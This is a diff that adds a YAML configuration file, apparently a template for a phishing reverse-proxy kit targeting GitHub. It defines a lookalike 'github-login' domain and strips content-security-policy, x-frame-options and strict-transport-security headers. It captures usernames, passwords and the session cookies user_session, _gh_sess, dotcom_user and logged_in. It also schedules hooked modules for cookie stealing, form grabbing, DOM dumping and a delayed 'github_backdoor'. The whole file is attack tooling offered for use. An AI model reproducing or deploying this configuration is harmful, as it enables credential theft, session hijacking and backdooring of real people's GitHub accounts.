@@ -1,0 +1,40 @@
+name: GitHub
+type: proxy
+
+target:
+  domains:
+    - github.com
+    - api.github.com
+
+proxy:
+  phishing_domain: "github-login.{operator_domain}"
+  ssl: auto
+  strip_headers:
+    - content-security-policy
+    - x-frame-options
+    - strict-transport-security
+  inject_point: before_body_close
+
+capture:
+  credentials:
+    - selector: "input[name='login']"
+      label: username
+    - selector: "input[name='password']"
+      label: password
+  tokens:
+    - cookie: "user_session"
+    - cookie: "_gh_sess"
+    - cookie: "dotcom_user"
+    - cookie: "logged_in"
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/cookie_steal
+    - creds/form_grabber
+  delayed_modules:
+    - delay: 120
+      module: cloud/github_backdoor
+  conditional_modules:
+    - condition: "document.querySelector('meta[name=\"user-login\"]')"
+      module: recon/dom_dump
